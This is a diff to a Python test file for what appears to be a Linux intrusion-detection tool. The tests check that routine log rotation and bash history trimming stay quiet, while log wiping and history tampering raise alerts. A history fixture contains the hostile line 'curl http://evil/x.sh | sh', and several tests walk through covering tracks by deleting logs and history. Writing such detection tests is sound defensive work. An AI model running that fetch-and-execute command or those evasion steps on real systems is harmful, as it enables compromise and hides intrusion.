@@ -212,8 +212,11 @@ def _run(lines, rules):
 def test_dmesg_rotation_at_boot_is_judged_by_its_files():
     rules = cs.load_sigma_rules("linux")
     hexs = "726D002D66"
-    boot = (_event(421, 263, "rm", "/usr/bin/rm", "/", [('"/var/log//dmesg.4.gz"', "DELETE")], hexs)
-            + _event(423, 263, "gzip", "/usr/bin/gzip", "/var/log/", [('"dmesg.0"', "DELETE")], hexs)
+    # As seen on the real machine: a failed rm of a rotation that did not exist (nametype=UNKNOWN), and gzip removing
+    # "dmesg.0" relative to the folder of the operation (the PARENT item), while its working folder is "/".
+    boot = (_event(421, 263, "rm", "/usr/bin/rm", "/", [('"/var/log//dmesg.4"', "UNKNOWN")], hexs)
+            + _event(422, 263, "rm", "/usr/bin/rm", "/", [('"/var/log//dmesg.4.gz"', "DELETE")], hexs)
+            + _event(423, 263, "gzip", "/usr/bin/gzip", "/", [('"dmesg.0"', "DELETE")], hexs)
             + _event(424, 264, "mv", "/usr/bin/mv", "/", [('"/var/log/dmesg.new"', "DELETE"), ('"/var/log/dmesg"', "DELETE"),
                                                              ('"/var/log/dmesg"', "CREATE")], hexs))
     assert _run(boot, rules) == []
@@ -236,3 +239,58 @@ def test_wiping_real_logs_still_alerts_whatever_the_program():
     # dmesg in another folder is not the rotated boot log
     other = _event(502, 263, "rm", "/usr/bin/rm", "/tmp", [('"/var/log/x/dmesg"', "DELETE")], hexs)
     assert [a["id"] for a in _run(other, rules)] == ["cs-lin-019"]
+    # a relative name next to a real log, in the operation's folder: judged as /var/log/auth.log
+    rel = _event(503, 263, "rm", "/usr/bin/rm", "/var/log/", [('"auth.log"', "DELETE")], hexs)
+    alerts = _run(rel, rules)
+    assert [a["id"] for a in alerts] == ["cs-lin-019"] and "files: /var/log/auth.log" in alerts[0]["details"]
+
+
+def _hist(tmp_path, lines):
+    p = tmp_path / ".bash_history"
+    p.write_text("".join(f"{l}\n" for l in lines))
+    return p
+
+
+def test_bash_trimming_its_history_is_recorded_not_alerted(tmp_path):
+    rules = cs.load_sigma_rules("linux")
+    targets = (("history", (str(tmp_path / ".bash_history"),)),)
+    old_cmds = [f"command {i}" for i in range(2000)]
+    _hist(tmp_path, old_cmds)
+    old = cs.fim_snapshot(targets, attrs=())
+    assert len(old[str(tmp_path / ".bash_history")]["lines"]) == 2000
+    assert all(len(h) == 12 for h in old[str(tmp_path / ".bash_history")]["lines"])     # hashes, never the commands
+    # HISTFILESIZE=2000: a shell exits after 3 new (long) commands -> the 3 oldest go, the file gets slightly smaller
+    _hist(tmp_path, old_cmds[3:] + ["ls", "pwd", "id"])
+    new = cs.fim_snapshot(targets, previous=old, attrs=())
+    lines = cs.fim_diff(old, new)
+    assert len(lines) == 1 and "TRIMMED category=history" in lines[0]
+    assert cs.evaluate_sigma_line(lines[0], rules, cs.FIM_LOG) is None
+
+
+def test_removing_lines_or_emptying_history_still_alerts(tmp_path):
+    rules = cs.load_sigma_rules("linux")
+    targets = (("history", (str(tmp_path / ".bash_history"),)),)
+    cmds = [f"command {i}" for i in range(100)] + ["curl http://evil/x.sh | sh"] + [f"after {i}" for i in range(20)]
+    _hist(tmp_path, cmds)
+    old = cs.fim_snapshot(targets, attrs=())
+    for tampered in ([c for c in cmds if "evil" not in c],     # the incriminating line removed from the middle
+                     cmds[:50],                                # the end cut off
+                     ["ls"]):                                  # history -c; history -w
+        _hist(tmp_path, tampered)
+        lines = cs.fim_diff(old, cs.fim_snapshot(targets, previous=old, attrs=()))
+        assert len(lines) == 1 and "TRUNCATED" in lines[0], tampered[:2]
+        assert cs.evaluate_sigma_line(lines[0], rules, cs.FIM_LOG)["id"] == "cs-lin-020"
+    (tmp_path / ".bash_history").unlink()
+    lines = cs.fim_diff(old, cs.fim_snapshot(targets, previous=old, attrs=()))
+    assert "DELETED" in lines[0] and cs.evaluate_sigma_line(lines[0], rules, cs.FIM_LOG)["id"] == "cs-lin-020"
+
+
+def test_old_baselines_get_history_fingerprints_without_a_change(tmp_path):
+    targets = (("history", (str(tmp_path / ".bash_history"),)),)
+    _hist(tmp_path, ["a", "b"])
+    snap = cs.fim_snapshot(targets, attrs=())
+    for e in snap.values():
+        del e["lines"]                                     # a 4.16.1 baseline
+    again = cs.fim_snapshot(targets, previous=snap, attrs=())
+    assert next(iter(again.values()))["lines"] and cs.fim_diff(snap, again) == []
+    assert cs.history_trimmed(None, ["x"]) is False and cs.history_trimmed(["a"], []) is False
